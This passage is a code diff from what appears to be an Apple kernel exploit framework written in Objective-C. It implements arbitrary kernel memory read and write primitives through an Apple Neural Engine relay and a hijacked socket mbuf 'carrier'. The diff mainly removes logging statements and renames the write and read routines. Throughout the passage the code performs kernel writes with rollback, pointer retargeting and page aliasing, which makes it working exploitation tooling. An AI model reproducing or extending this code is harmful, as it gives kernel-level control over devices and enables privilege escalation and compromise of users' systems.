+    [self releaseObservedLoadResult:ackMaxResult];
     _bulkReadAckReady = YES;
-    [self emit:[NSString stringWithFormat:
-        @"KBULK ACK_READY control=%@ data=%@ observes=%@ flavor=%u count=%u",
-        Hex64(ackControl), Hex64(ackOriginalData),
-        Hex64(primaryPointerField), _profile->bulkReadAckFlavor,
-        _profile->bulkReadAckCount]];
 
     NSError *freezeError = nil;
     BOOL freezeLast = [self write64MaxAtAddress:control
@@ -3142,7 +2706,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         return [self fail:[NSString stringWithFormat:
             @"bulk primary-cache freeze failed: %@; cleanup=%@%@",
             freezeError.localizedDescription ?: @"unknown",
-            cleaned ? @"PASS" : @"FAIL",
+            cleaned ? @"succeeded" : @"failed",
             cleanupError ? [NSString stringWithFormat:@" (%@)",
                 cleanupError.localizedDescription] : @""]
                          code:84 error:error];
@@ -3155,16 +2719,12 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         BOOL cleaned = [self endBulkReadSessionWithError:&cleanupError];
         return [self fail:[NSString stringWithFormat:
             @"bulk frozen-cache check failed kr=0x%x count=%u; cleanup=%@%@",
-            hostReturn, hostCount, cleaned ? @"PASS" : @"FAIL",
+            hostReturn, hostCount, cleaned ? @"succeeded" : @"failed",
             cleanupError ? [NSString stringWithFormat:@" (%@)",
                 cleanupError.localizedDescription] : @""]
                          code:84 error:error];
     }
 
-    [self emit:[NSString stringWithFormat:
-        @"KBULK BEGIN control=%@ data=%@ flavor=%u count=%u window=0x%lx ack=1",
-        Hex64(control), Hex64(originalData), _profile->bulkReadFlavor,
-        _profile->bulkReadCount, (unsigned long)windowSize]];
     return YES;
 }
 
@@ -3198,11 +2758,9 @@ static void KSLideLogToContext(void *opaque, const char *message) {
 }
 
 - (BOOL)waitForBulkReadDataPointer:(uint64_t)value
-                             phase:(NSString *)phase
                              error:(NSError **)error {
     uint64_t start = mach_absolute_time();
     uint64_t observed = 0;
-    NSUInteger polls = 0;
     while (ElapsedMilliseconds(start) <= 1500) {
         NSError *pollError = nil;
         if (![self copyBulkReadAcknowledgedPointer:&observed
@@ -3212,14 +2770,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                 pollError.localizedDescription ?: @"unknown"]
                              code:85 error:error];
         }
-        ++polls;
-        if (observed == value) {
-            [self emit:[NSString stringWithFormat:
-                @"KBULK ACK phase=%@ value=%@ polls=%lu elapsed_ms=%llu",
-                phase ?: @"retarget", Hex64(value), (unsigned long)polls,
-                ElapsedMilliseconds(start)]];
-            return YES;
-        }
+        if (observed == value) return YES;
         usleep(1000);
     }
     return [self fail:[NSString stringWithFormat:
@@ -3227,22 +2778,17 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         Hex64(value), Hex64(observed)] code:85 error:error];
 }
 
-- (void)releaseObservedLoadResult:(KRWModelLoadResult *)result
-                            phase:(NSString *)phase {
+- (void)releaseObservedLoadResult:(KRWModelLoadResult *)result {
     if (!result || result.programHandle == 0) return;
-    NSError *releaseError = nil;
-    BOOL queued = [_transport acknowledgeObservedLoadResult:result
-                                                       error:&releaseError];
-    [self emit:[NSString stringWithFormat:
-        @"KBULK LOAD_RELEASE phase=%@ handle=%llu queued=%d fallback=%d%@%@",
-        phase ?: @"observed", result.programHandle, queued, !queued,
-        releaseError ? @" error=" : @"",
-        releaseError.localizedDescription ?: @""]];
+    // Every result already owns a delayed unload. Queue an immediate unload
+    // after the mapped store is visible. If this request fails, the delayed
+    // unload remains responsible for releasing the model.
+    NSError *ignored = nil;
+    [_transport acknowledgeObservedLoadResult:result error:&ignored];
 }
 
 - (BOOL)setBulkReadDataPointer:(uint64_t)value
                     forceExact:(BOOL)forceExact
-                         phase:(NSString *)phase
                          error:(NSError **)error {
     if (!_bulkReadSessionActive || !_bulkReadAckReady) {
         return [self fail:@"bulk pointer update without an acknowledged session"
@@ -3257,47 +2803,33 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         value > previous;
     _bulkReadPointerUncertain = YES;
     BOOL issued = NO;
-    NSString *route = nil;
     KRWModelLoadResult *zeroResult = nil;
     KRWModelLoadResult *maxResult = nil;
     if (monotonic) {
-        route = @"monotonic-max";
         issued = [self write64MaxAtAddress:_bulkReadControl + 0x18
                                      value:value loadResult:&maxResult
                                      error:error];
     } else if (UsesComposedExactWrite(_profile)) {
-        route = ComposedExactWriteRoute(_profile);
         // The acknowledgement cache treats the pointer field as data, so it
         // safely observes the zero+max pair without dereferencing the zero.
-        issued = [self bootstrapWrite64AtAddress:_bulkReadControl + 0x18
+        issued = [self composedWrite64AtAddress:_bulkReadControl + 0x18
                                            value:value
                                   zeroLoadResult:&zeroResult
                                    maxLoadResult:&maxResult
                                            error:error];
     } else {
-        route = @"direct-exact";
-        issued = [self write64AtAddress:_bulkReadControl + 0x18
+        issued = [self write64ExactAtAddress:_bulkReadControl + 0x18
                                   value:value error:error];
     }
     if (!issued) return NO;
 
-    uint64_t waitStart = mach_absolute_time();
-    if (![self waitForBulkReadDataPointer:value phase:phase error:error]) {
+    if (![self waitForBulkReadDataPointer:value error:error]) {
         return NO;
     }
-    uint64_t settleMs = ElapsedMilliseconds(waitStart);
-    [self releaseObservedLoadResult:zeroResult
-                              phase:[NSString stringWithFormat:
-                                  @"pointer-%@-zero", phase ?: @"retarget"]];
-    [self releaseObservedLoadResult:maxResult
-                              phase:[NSString stringWithFormat:
-                                  @"pointer-%@-max", phase ?: @"retarget"]];
+    [self releaseObservedLoadResult:zeroResult];
+    [self releaseObservedLoadResult:maxResult];
     _bulkReadCurrentData = value;
     _bulkReadPointerUncertain = NO;
-    [self emit:[NSString stringWithFormat:
-        @"KBULK POINTER phase=%@ from=%@ to=%@ route=%@ settle_ms=%llu ack=1",
-        phase ?: @"retarget", Hex64(previous), Hex64(value), route,
-        settleMs]];
     return YES;
 }
 
@@ -3349,10 +2881,9 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         uint64_t windowStart = cursor & ~((uint64_t)windowSize - 1);
         size_t sourceOffset = (size_t)(cursor - windowStart);
         amount = MIN(amount, windowSize - sourceOffset);
-        BOOL didRetarget = _bulkReadCurrentData != windowStart;
-        if (didRetarget &&
+        if (_bulkReadCurrentData != windowStart &&
             ![self setBulkReadDataPointer:windowStart forceExact:NO
-                                    phase:@"read" error:error]) {
+                                    error:error]) {
             return NO;
         }
 
@@ -3370,11 +2901,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         }
         memcpy(destination, (const uint8_t *)words + sourceOffset, amount);
         ++_bulkReadWindowCount;
-        [self emit:[NSString stringWithFormat:
-            @"KBULK WINDOW index=%lu source=%@ offset=0x%lx size=0x%lx retarget=%d",
-            (unsigned long)_bulkReadWindowCount, Hex64(windowStart),
-            (unsigned long)sourceOffset, (unsigned long)amount,
-            didRetarget]];
         destination += amount;
         cursor += amount;
         remaining -= amount;
@@ -3384,7 +2910,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
 
 - (BOOL)waitForBulkReadValue:(uint64_t)value
                    atAddress:(uint64_t)address
-                       phase:(NSString *)phase
                        error:(NSError **)error {
     if (!_bulkReadSessionActive || !_bulkReadAckReady) {
         return [self fail:@"observed write requires an acknowledged bulk session"
@@ -3404,7 +2929,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     const size_t sourceOffset = (size_t)(address - _bulkReadCurrentData);
     uint64_t start = mach_absolute_time();
     uint64_t observed = 0;
-    NSUInteger polls = 0;
     while (ElapsedMilliseconds(start) <= 1500) {
         if (_bulkReadValuePollCount >= kBulkReadPollLimit) {
             return [self fail:@"observed write poll limit reached"
@@ -3416,7 +2940,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             _profile->bulkReadFlavor, _profile->bulkReadCount, 1,
             words, &hostCount);
         ++_bulkReadValuePollCount;
-        ++polls;
         if (hostReturn != KERN_SUCCESS ||
             hostCount != _profile->bulkReadCount) {
             return [self fail:[NSString stringWithFormat:
@@ -3425,13 +2948,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         }
         memcpy(&observed, (const uint8_t *)words + sourceOffset,
                sizeof(observed));
-        if (observed == value) {
-            [self emit:[NSString stringWithFormat:
-                @"KBULK VALUE phase=%@ address=%@ value=%@ polls=%lu elapsed_ms=%llu",
-                phase ?: @"write", Hex64(address), Hex64(value),
-                (unsigned long)polls, ElapsedMilliseconds(start)]];
-            return YES;
-        }
+        if (observed == value) return YES;
         usleep(1000);
     }
     return [self fail:[NSString stringWithFormat:
@@ -3450,7 +2967,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     if ((address & 7) != 0 || !IsCanonicalKernelAddress(address) ||
         __builtin_add_overflow(address, sizeof(uint64_t), &addressEnd) ||
         !IsCanonicalKernelAddress(addressEnd - 1)) {
-        return [self fail:@"observed write requires a canonical aligned qword"
+        return [self fail:@"observed write requires a canonical aligned 8-byte word"
                          code:87 error:error];
     }
 
@@ -3485,18 +3002,11 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                             size:sizeof(baseline) error:error]) {
         return NO;
     }
-    if (baseline == value) {
-        [self emit:[NSString stringWithFormat:
-            @"KBULK WRITE address=%@ value=%@ route=already-equal verified=1",
-            Hex64(address), Hex64(value)]];
-        return YES;
-    }
+    if (baseline == value) return YES;
 
-    uint64_t writeStart = mach_absolute_time();
     NSError *writeError = nil;
     KRWModelLoadResult *zeroResult = nil;
     KRWModelLoadResult *maxResult = nil;
-    NSString *route = nil;
     BOOL issued = NO;
     const BOOL h12DirectZero = _profile->hwxCPUSubtype == 3 &&
         _profile->zeroMapCount == 1 && value == 0;
@@ -3504,34 +3014,26 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         // H12's native zero carrier can publish parser residue after the
         // zero store. Its sealed direct writer has a dedicated exact-zero
         // route, so retain that route for a requested final zero.
-        route = @"h12-direct-zero";
-        issued = [self write64AtAddress:address value:value
+        issued = [self write64ExactAtAddress:address value:value
                                   error:&writeError];
     } else if (value == UINT64_MAX) {
-        route = @"max-no-zero";
         issued = [self write64MaxAtAddress:address value:value
                                  loadResult:&maxResult error:&writeError];
     } else if (UsesComposedExactWrite(_profile)) {
-        route = ComposedExactWriteRoute(_profile);
-        issued = [self bootstrapWrite64AtAddress:address value:value
+        issued = [self composedWrite64AtAddress:address value:value
                                   zeroLoadResult:&zeroResult
                                    maxLoadResult:&maxResult
                                            error:&writeError];
     } else {
-        route = @"direct-exact";
-        issued = [self write64AtAddress:address value:value
+        issued = [self write64ExactAtAddress:address value:value
                                   error:&writeError];
     }
     BOOL verified = issued &&
         [self waitForBulkReadValue:value atAddress:address
-                            phase:@"write" error:&writeError];
+                            error:&writeError];
     if (verified) {
-        [self releaseObservedLoadResult:zeroResult phase:@"value-write-zero"];
-        [self releaseObservedLoadResult:maxResult phase:@"value-write-max"];
-        [self emit:[NSString stringWithFormat:
-            @"KBULK WRITE address=%@ from=%@ to=%@ route=%@ verified=1 elapsed_ms=%llu",
-            Hex64(address), Hex64(baseline), Hex64(value), route,
-            ElapsedMilliseconds(writeStart)]];
+        [self releaseObservedLoadResult:zeroResult];
+        [self releaseObservedLoadResult:maxResult];
         return YES;
     }
 
@@ -3544,35 +3046,33 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     const BOOL h12RollbackZero = _profile->hwxCPUSubtype == 3 &&
         _profile->zeroMapCount == 1 && baseline == 0;
     if (h12RollbackZero) {
-        rollbackIssued = [self write64AtAddress:address value:baseline
+        rollbackIssued = [self write64ExactAtAddress:address value:baseline
                                           error:&rollbackError];
     } else if (baseline == UINT64_MAX) {
         rollbackIssued = [self write64MaxAtAddress:address value:baseline
                                          loadResult:&rollbackMax
                                               error:&rollbackError];
     } else if (UsesComposedExactWrite(_profile)) {
-        rollbackIssued = [self bootstrapWrite64AtAddress:address
+        rollbackIssued = [self composedWrite64AtAddress:address
                                                    value:baseline
                                           zeroLoadResult:&rollbackZero
                                            maxLoadResult:&rollbackMax
                                                    error:&rollbackError];
     } else {
-        rollbackIssued = [self write64AtAddress:address value:baseline
+        rollbackIssued = [self write64ExactAtAddress:address value:baseline
                                           error:&rollbackError];
     }
     BOOL rollbackVerified = rollbackIssued &&
         [self waitForBulkReadValue:baseline atAddress:address
-                            phase:@"rollback" error:&rollbackError];
+                            error:&rollbackError];
     if (rollbackVerified) {
-        [self releaseObservedLoadResult:rollbackZero
-                                  phase:@"value-rollback-zero"];
-        [self releaseObservedLoadResult:rollbackMax
-                                  phase:@"value-rollback-max"];
+        [self releaseObservedLoadResult:rollbackZero];
+        [self releaseObservedLoadResult:rollbackMax];
     }
     return [self fail:[NSString stringWithFormat:
         @"observed write failed: %@; rollback=%@%@",
         writeError.localizedDescription ?: @"carrier or verification failure",
-        rollbackVerified ? @"PASS" : @"FAIL",
+        rollbackVerified ? @"succeeded" : @"failed",
         rollbackError ? [NSString stringWithFormat:@" (%@)",
             rollbackError.localizedDescription] : @""]
                      code:87 error:error];
@@ -3610,7 +3110,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                          code:89 error:error];
     }
 
-    uint64_t operationStart = mach_absolute_time();
     NSMutableData *original = [NSMutableData dataWithLength:shadowLength];
     NSMutableData *desired = [NSMutableData dataWithLength:shadowLength];
     if (![self bulkReadAtAddress:shadowStart output:original.mutableBytes
@@ -3692,17 +3191,12 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         return [self fail:[NSString stringWithFormat:
             @"observed buffer write failed (%@); rollback=%@%@",
             operationError.localizedDescription ?: @"unknown",
-            rolledBack ? @"PASS" : @"FAIL",
+            rolledBack ? @"succeeded" : @"failed",
             rollbackError ? [NSString stringWithFormat:@" (%@)",
                 rollbackError.localizedDescription] : @""]
                          code:89 error:error];
     }
 
-    [self emit:[NSString stringWithFormat:
-        @"KBULK BUFFER_WRITE address=%@ size=0x%zx envelope=%@+0x%zx qwords=%lu changed=%lu verified=1 elapsed_ms=%llu",
-        Hex64(address), size, Hex64(shadowStart), shadowLength,
-        (unsigned long)wordCount, (unsigned long)changedCount,
-        ElapsedMilliseconds(operationStart)]];
     return YES;
 }
 
@@ -3714,9 +3208,9 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     }
 
     if (![self supportsStableSocketCarrier]) {
-        _readPrimitive = KRWModeledRead;
-        _writePrimitive = KRWModeledWrite;
-        [self emit:@"KRW PRIMITIVE ready route=modeled read=1 write=1"];
+        _readPrimitive = KRWANERead;
+        _writePrimitive = KRWANEWrite;
+        [self emit:@"KRW carrier selected: ANE"];
         return YES;
     }
 
@@ -3742,7 +3236,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     }
     _readPrimitive = KRWSocketRead;
     _writePrimitive = KRWSocketWrite;
-    [self emit:@"KRW PRIMITIVE ready route=socket read=1 write=1 ane_stopped=1"];
+    [self emit:@"KRW carrier selected: socket"];
     return YES;
 }
 
@@ -3804,7 +3298,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                 failure = @"socket carrier setup reached its 64-read limit";
                 return NO;
             }
-            if (![self read64AtAddress:address value:value
+            if (![self aneRead64AtAddress:address value:value
                                  error:&operationError]) {
                 failure = [NSString stringWithFormat:@"%@ read failed: %@",
                     label, operationError.localizedDescription ?: @"unknown"];
@@ -4020,10 +3514,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                     return -1;
                 }
                 *alias = mapped;
-                [self emit:[NSString stringWithFormat:
-                    @"SOCKET_PAPT_MATCH range=%u physical=%@ alias=%@ pages=%llu",
-                    rangeIndex, Hex64(physical), Hex64(mapped),
-                    (unsigned long long)range->pageCount]];
                 return 1;
             };
             BOOL (^mapPhysical)(uint64_t, uint64_t *) =
@@ -4165,9 +3655,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             message->extentData = pageAlias + 0x300;
             message->length = 8;
             __sync_synchronize();
-            [self emit:[NSString stringWithFormat:
-                @"SOCKET_MBUF_APP_PAGE installed socket=%@ alias=%@ reads=%lu",
-                Hex64(socketAddress), Hex64(pageAlias), (unsigned long)reads]];
 
             uint64_t value = 0;
             if (recv(fds[1], &value, sizeof(value),
@@ -4301,13 +3788,12 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             }
         }
         if (scratchNeedsRestore) {
-            [self emit:@"SOCKET_MBUF_KERNEL_SCRATCH restore_failed"];
+            failure = failure ?: @"socket carrier scratch restore failed";
         }
         if (passed && scratchRestored && !scratchNeedsRestore) {
             _socketCarrierPage = page;
             _socketCarrierFDs[0] = fds[0];
             _socketCarrierFDs[1] = fds[1];
-            _socketCarrierAlias = pageAlias;
             _socketCarrierSocket = socketAddress;
             memcpy(_socketCarrierSavedQueue, savedQueue, sizeof(savedQueue));
             _socketCarrierActive = YES;
@@ -4354,9 +3840,9 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                                           error:&repairError];
                 if (!wrote) {
                     repaired = NO;
-                    [self emit:[NSString stringWithFormat:
-                        @"SOCKET_MBUF_APP_PAGE repair_failed field=%u error=%@",
-                        index, repairError.localizedDescription ?: @"unknown"]];
+                    failure = [NSString stringWithFormat:
+                        @"socket carrier cleanup failed at field %u: %@",
+                        index, repairError.localizedDescription ?: @"unknown"];
                 }
             }
             queueRestored = repaired;
@@ -4369,7 +3855,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                 munmap(page, kKernelPageSize);
             }
         } else {
-            [self emit:@"SOCKET_MBUF_APP_PAGE cleanup_failed retained=1"];
+            failure = failure ?: @"socket carrier cleanup retained resources";
         }
         }
         [_transport setStopReadRetriesAfterObservedStore:NO];
@@ -4378,10 +3864,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         return [self fail:failure ?: @"stable socket carrier setup failed"
                          code:89 error:error];
     }
-    [self emit:[NSString stringWithFormat:
-        @"SOCKET_MBUF_CARRIER ACTIVE profile=%s socket=%@ alias=%@ reads_setup=%lu ane_setup_writes=1 kernel_read=1 kernel_write_restore=1 mutex_poisoned=0",
-        _profile->identifier, Hex64(socketAddress), Hex64(pageAlias),
-        (unsigned long)reads]];
     return YES;
 }
 
@@ -4424,7 +3906,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                 @"stable socket read copied %zd of %zu bytes at %@ errno=%d",
                 copied, amount, Hex64(cursor), errno] code:90 error:error];
         }
-        ++_socketCarrierReadCalls;
         cursor += amount;
         destination += amount;
         remaining -= amount;
@@ -4465,7 +3946,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             written, size, normalized, Hex64(address), errno]
                          code:91 error:error];
     }
-    ++_socketCarrierWriteCalls;
     return YES;
 }
 
@@ -4543,7 +4023,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     return [self fail:[NSString stringWithFormat:
         @"stable socket write failed (%@); rollback=%@",
         operationError.localizedDescription ?: @"unknown",
-        restored ? @"PASS" : @"FAIL"] code:92 error:error];
+        restored ? @"succeeded" : @"failed"] code:92 error:error];
 }
 
 - (BOOL)closeStableSocketCarrierWithError:(NSError **)error {
@@ -4628,7 +4108,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     BOOL pageReleased = _socketCarrierPage == NULL;
     BOOL retained = closedCount != 2 || !pageReleased;
     if (!retained) {
-        _socketCarrierAlias = 0;
         _socketCarrierSocket = 0;
         memset(_socketCarrierSavedQueue, 0,
                sizeof(_socketCarrierSavedQueue));
@@ -4643,10 +4122,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             [releaseErrors componentsJoinedByString:@", "], closedCount,
             pageReleased, retained] code:93 error:error];
     }
-    [self emit:[NSString stringWithFormat:
-        @"SOCKET_MBUF_CARRIER DEINIT PASS queue_restored=1 mutex_poisoned=0 fds_closed=2 page_released=1 retained=0 reads=%llu writes=%llu",
-        (unsigned long long)_socketCarrierReadCalls,
-        (unsigned long long)_socketCarrierWriteCalls]];
     return YES;
 }
 
@@ -4662,7 +4137,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         NSError *directError = nil;
         BOOL directRestore = NO;
         if (UsesComposedExactWrite(_profile) && _profile->zeroMapCount == 1) {
-            directRestore = [self bootstrapWrite64AtAddress:
+            directRestore = [self composedWrite64AtAddress:
                 _bulkReadControl + 0x18
                                                    value:_bulkReadOriginalData
                                                    error:&directError];
@@ -4682,7 +4157,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                 directError.localizedDescription ?: @"unknown"]
                          code:86 error:error];
         }
-        [self emit:@"KBULK END partial=1 pointer_restored=1 ack_ready=0"];
         return YES;
     }
 
@@ -4702,7 +4176,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     NSError *restoreError = nil;
     BOOL restored = [self setBulkReadDataPointer:_bulkReadOriginalData
                                       forceExact:_bulkReadPointerUncertain
-                                           phase:@"restore"
                                            error:&restoreError];
     if (!restored) {
         return [self fail:[NSString stringWithFormat:
@@ -4732,24 +4205,22 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             }
         } else if (UsesComposedExactWrite(_profile) &&
                    _profile->zeroMapCount == 1) {
-            ackRestored = [self bootstrapWrite64AtAddress:
+            ackRestored = [self composedWrite64AtAddress:
                 _bulkReadAckControl + 0x18
                                                    value:_bulkReadAckOriginalData
                                           zeroLoadResult:&ackRestoreZero
                                            maxLoadResult:&ackRestoreMax
                                                    error:&restoreError];
         } else {
-            ackRestored = [self write64AtAddress:_bulkReadAckControl + 0x18
+            ackRestored = [self write64ExactAtAddress:_bulkReadAckControl + 0x18
                                            value:_bulkReadAckOriginalData
                                            error:&restoreError];
         }
         if (ackRestored) {
             _bulkReadAckCurrentData = _bulkReadAckOriginalData;
             _bulkReadAckPointerUncertain = NO;
-            [self releaseObservedLoadResult:ackRestoreZero
-                                      phase:@"ack-restore-zero"];
-            [self releaseObservedLoadResult:ackRestoreMax
-                                      phase:@"ack-restore-max"];
+            [self releaseObservedLoadResult:ackRestoreZero];
+            [self releaseObservedLoadResult:ackRestoreMax];
         }
     }
     if (!ackRestored) {
@@ -4788,10 +4259,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             @"bulk acknowledgement-cache refresh failed kr=0x%x count=%u",
             hostReturn, hostCount] code:86 error:error];
     }
-    [self releaseObservedLoadResult:ackCurrentResult
-                              phase:@"ack-rearm-current"];
-    [self releaseObservedLoadResult:ackLastResult
-                              phase:@"ack-rearm-last"];
+    [self releaseObservedLoadResult:ackCurrentResult];
+    [self releaseObservedLoadResult:ackLastResult];
 
     KRWModelLoadResult *currentResult = nil;
     KRWModelLoadResult *lastResult = nil;
@@ -4818,13 +4287,9 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             @"bulk primary-cache refresh failed kr=0x%x count=%u",
             hostReturn, hostCount] code:86 error:error];
     }
-    [self releaseObservedLoadResult:currentResult
-                              phase:@"primary-rearm-current"];
-    [self releaseObservedLoadResult:lastResult
-                              phase:@"primary-rearm-last"];
+    [self releaseObservedLoadResult:currentResult];
+    [self releaseObservedLoadResult:lastResult];
 
-    NSUInteger windows = _bulkReadWindowCount;
-    uint64_t elapsed = ElapsedMilliseconds(_bulkReadSessionStartTicks);
     _bulkReadSessionActive = NO;
     _bulkReadControl = 0;
     _bulkReadOriginalData = 0;
@@ -4839,50 +4304,34 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     _bulkReadPointerPollCount = 0;
     _bulkReadValuePollCount = 0;
     _bulkReadSessionStartTicks = 0;
-    [self emit:[NSString stringWithFormat:
-        @"KBULK END windows=%lu pointer_restored=1 ack_restored=1 controls_rearmed=1 elapsed_ms=%llu",
-        (unsigned long)windows, elapsed]];
     return YES;
 }
 
 #pragma mark - Buffer API
 
-- (BOOL)cleanReadAtAddress:(uint64_t)address
+- (BOOL)aneReadAtAddress:(uint64_t)address
                     output:(void *)output
                       size:(size_t)size
                      error:(NSError **)error {
     if (size == 0) return YES;
-    uint64_t cleanReadStart = mach_absolute_time();
     uint64_t end = 0;
     if (!output || !IsCanonicalKernelAddress(address) ||
         __builtin_add_overflow(address, (uint64_t)size - 1, &end) ||
         !IsCanonicalKernelAddress(end)) {
-        return [self fail:@"clean read received an invalid kernel range"
+        return [self fail:@"ANE read received an invalid kernel range"
                          code:63 error:error];
     }
 
     // Compose arbitrary buffers from the fixed HOST_VM_INFO64 copyout relay.
-    // Each qword read exact-restores the relay before returning; the caller's
+    // Each 8-byte read restores the relay before returning. The caller's
     // target is never modified.
     uint8_t *destination = output;
     uint64_t cursor = address;
     size_t remaining = size;
-    uint64_t firstWord = address & ~7ULL;
-    uint64_t lastWord = end & ~7ULL;
-    NSUInteger wordCount = (NSUInteger)(((lastWord - firstWord) >> 3) + 1);
-    NSUInteger wordIndex = 0;
-    [self emit:[NSString stringWithFormat:
-        @"CLEAN_READ PLAN address=%@ size=0x%zx first=%@ last=%@ qwords=%lu",
-        Hex64(address), size, Hex64(firstWord), Hex64(lastWord),
-        (unsigned long)wordCount]];
     while (remaining != 0) {
         uint64_t wordAddress = cursor & ~7ULL;
         uint64_t word = 0;
-        [self emit:[NSString stringWithFormat:
-            @"CLEAN_READ PROGRESS current=%lu total=%lu pointer=%@ elapsed_ms=%llu",
-            (unsigned long)(wordIndex + 1), (unsigned long)wordCount,
-            Hex64(wordAddress), ElapsedMilliseconds(cleanReadStart)]];
-        if (![self read64AtAddress:wordAddress value:&word error:error]) {
+        if (![self aneRead64AtAddress:wordAddress value:&word error:error]) {
             return NO;
         }
         size_t wordOffset = (size_t)(cursor - wordAddress);
@@ -4892,36 +4341,30 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         destination += amount;
         cursor += amount;
         remaining -= amount;
-        ++wordIndex;
     }
-    [self emit:[NSString stringWithFormat:
-        @"CLEAN_READ PASS address=%@ size=0x%zx primitive=ane_fixed_copyout_qword target_mutation=0 relay_restored=1 qwords=%lu elapsed_ms=%llu",
-        Hex64(address), size, (unsigned long)wordCount,
-        ElapsedMilliseconds(cleanReadStart)]];
     return YES;
 }
 
-- (BOOL)cleanWriteAtAddress:(uint64_t)address
+- (BOOL)aneWriteAtAddress:(uint64_t)address
                       input:(const void *)input
                        size:(size_t)size
                       error:(NSError **)error {
     if (size == 0) return YES;
-    uint64_t cleanWriteStart = mach_absolute_time();
     uint64_t last = 0;
     if (!input || !IsCanonicalKernelAddress(address) ||
         __builtin_add_overflow(address, (uint64_t)size - 1, &last) ||
         !IsCanonicalKernelAddress(last)) {
-        return [self fail:@"clean write received an invalid kernel range"
+        return [self fail:@"ANE write received an invalid kernel range"
                          code:71 error:error];
     }
 
-    // Snapshot every aligned qword touched by the request and merge only the
-    // caller's bytes. Eight-byte stores cannot cross a 16 KiB page boundary.
+    // Snapshot every aligned 8-byte word touched by the request and merge only
+    // the caller's bytes. An 8-byte store cannot cross a 16 KiB page boundary.
     uint64_t shadowStart = address & ~7ULL;
     uint64_t shadowLast = last & ~7ULL;
     uint64_t wordCount64 = ((shadowLast - shadowStart) >> 3) + 1;
     if (wordCount64 > NSUIntegerMax / sizeof(uint64_t)) {
-        return [self fail:@"clean write shadow is too large" code:73 error:error];
+        return [self fail:@"ANE write shadow is too large" code:73 error:error];
     }
     NSUInteger wordCount = (NSUInteger)wordCount64;
     NSUInteger shadowLength = wordCount * sizeof(uint64_t);
@@ -4929,17 +4372,9 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     NSMutableData *desired = [NSMutableData dataWithLength:shadowLength];
     uint64_t *originalWords = original.mutableBytes;
     uint64_t *desiredWords = desired.mutableBytes;
-    [self emit:[NSString stringWithFormat:
-        @"CLEAN_WRITE PLAN address=%@ size=0x%zx envelope=%@+0x%zx qwords=%lu",
-        Hex64(address), size, Hex64(shadowStart), shadowLength,
-        (unsigned long)wordCount]];
     for (NSUInteger index = 0; index < wordCount; ++index) {
         uint64_t wordAddress = shadowStart + index * sizeof(uint64_t);
-        [self emit:[NSString stringWithFormat:
-            @"CLEAN_WRITE PROGRESS phase=snapshot current=%lu total=%lu pointer=%@ elapsed_ms=%llu",
-            (unsigned long)(index + 1), (unsigned long)wordCount,
-            Hex64(wordAddress), ElapsedMilliseconds(cleanWriteStart)]];
-        if (![self read64AtAddress:wordAddress
+        if (![self aneRead64AtAddress:wordAddress
                              value:&originalWords[index]
                              error:error]) {
             return NO;
@@ -4948,28 +4383,13 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     }
     NSUInteger payloadOffset = (NSUInteger)(address - shadowStart);
     memcpy((uint8_t *)desired.mutableBytes + payloadOffset, input, size);
-    NSUInteger changedCount = 0;
-    for (NSUInteger index = 0; index < wordCount; ++index) {
-        if (desiredWords[index] != originalWords[index]) ++changedCount;
-    }
-    [self emit:[NSString stringWithFormat:
-        @"CLEAN_WRITE MUTATION target=%@ changed=%lu qwords=%lu elapsed_ms=%llu",
-        Hex64(address), (unsigned long)changedCount, (unsigned long)wordCount,
-        ElapsedMilliseconds(cleanWriteStart)]];
 
     NSMutableIndexSet *attempted = [NSMutableIndexSet indexSet];
     NSError *operationError = nil;
     BOOL operationOK = YES;
-    NSUInteger changedIndex = 0;
     for (NSUInteger index = 0; index < wordCount; ++index) {
         if (desiredWords[index] == originalWords[index]) continue;
         uint64_t wordAddress = shadowStart + index * sizeof(uint64_t);
-        ++changedIndex;
-        [self emit:[NSString stringWithFormat:
-            @"CLEAN_WRITE PROGRESS phase=store current=%lu total=%lu pointer=%@ value=%@ elapsed_ms=%llu",
-            (unsigned long)changedIndex, (unsigned long)changedCount,
-            Hex64(wordAddress), Hex64(desiredWords[index]),
-            ElapsedMilliseconds(cleanWriteStart)]];
         [attempted addIndex:index];
         if (![self write64ExactAtAddress:wordAddress
                                    value:desiredWords[index]
@@ -4978,48 +4398,32 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             break;
         }
         uint64_t observed = 0;
-        [self emit:[NSString stringWithFormat:
